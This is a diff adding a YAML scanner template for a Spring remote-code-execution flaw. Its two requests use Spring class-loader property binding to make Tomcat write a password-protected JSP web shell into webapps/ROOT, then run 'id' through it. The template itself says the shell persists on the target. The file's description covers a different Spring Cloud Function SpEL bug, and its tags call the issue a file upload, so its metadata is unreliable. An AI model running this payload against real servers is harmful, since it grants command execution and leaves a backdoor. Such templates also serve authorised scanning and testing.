@@ -1,0 +1,80 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-3217
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: /
+    Headers: |-
+      suffix: %>//
+      c1: Runtime
+      c2: <%
+      Content-Type: application/x-www-form-urlencoded
+    PostData: class.module.classLoader.resources.context.parent.pipeline.first.pattern=%25%7Bc2%7Di%20if(%22j%22.equals(request.getParameter(%22pwd%22)))%7B%20java.io.InputStream%20in%20%3D%20%25%7Bc1%7Di.getRuntime().exec(request.getParameter(%22cmd%22)).getInputStream()%3B%20int%20a%20%3D%20-1%3B%20byte%5B%5D%20b%20%3D%20new%20byte%5B2048%5D%3B%20while((a%3Din.read(b))!%3D-1)%7B%20out.println(new%20String(b))%3B%20%7D%20%7D%20%25%7Bsuffix%7Di&class.module.classLoader.resources.context.parent.pipeline.first.suffix=.jsp&class.module.classLoader.resources.context.parent.pipeline.first.directory=webapps/ROOT&class.module.classLoader.resources.context.parent.pipeline.first.prefix=ops&class.module.classLoader.resources.context.parent.pipeline.first.fileDateFormat=
+    AdditionalParams: ""
+    Remark: 第1步：知识补全探测请求
+    ExecuteCondition: ""
+  - Method: GET
+    Url: /ops.jsp?pwd=j&cmd=id
+    Headers: ""
+    PostData: ""
+    AdditionalParams: ""
+    Remark: 第2步：知识补全探测请求
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains
+    Content: uid=
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 75
+Author: TestSecScan
+CweId: CWE-434
+CvssScore: "9.8"
+Fingerprint: ""
+Lang:
+  - java
+Tags:
+  - file-upload
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: spring-core-rce
+    Description: |-
+      从各大厂公开的漏洞通告中可以看到漏洞成因是因为当使用路由功能时，Spring Cloud Function将请求头中的“spring.cloud.function.routing-expression”参数作为 SpEL表达式进行处理，造成SpEL表达式注入漏洞，成功利用此漏洞可实现任意代码执行。
+      语料完整转写的写入+回读利用链：第 1 步按原文 PoC 写入文件（功能性载荷，用户已授权），第 2 步访问回读路径；响应命中特征「uid=」即判定。
+      目标已修复/路径权限变化时漏报；写入的探测文件会留在目标上，命中后须清理并人工复核。
+    Solution: 对上传文件做扩展名与内容白名单校验；存储目录与执行权限隔离；升级官方修复版本。
+    AffectedProducts: spring-core-rce
+  en:
+    Name: spring-core-rce Arbitrary File Upload (Fetch-back Verify)
+    Description: |-
+      Corpus-transcribed write-then-fetch chain: step 1 writes the PoC file (functional payload, user-authorized), step 2 reads it back; "uid=" in the response confirms it.
+      Misses when patched or path permissions changed; the probe file persists — clean up and review after a hit.
+    Solution: Whitelist-validate uploaded file extensions and content; isolate storage from execution; upgrade to the official fixed version.
+    AffectedProducts: spring-core-rce
+PocType: yaml
+AddTime: 2026-11-01T00:00:00+08:00
+References: https://www.yuque.com/lemonlove7/wiki/ph886ra5oe2exubx
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 2
+SearchText: ""
+Hash: ""
+Vip: 0
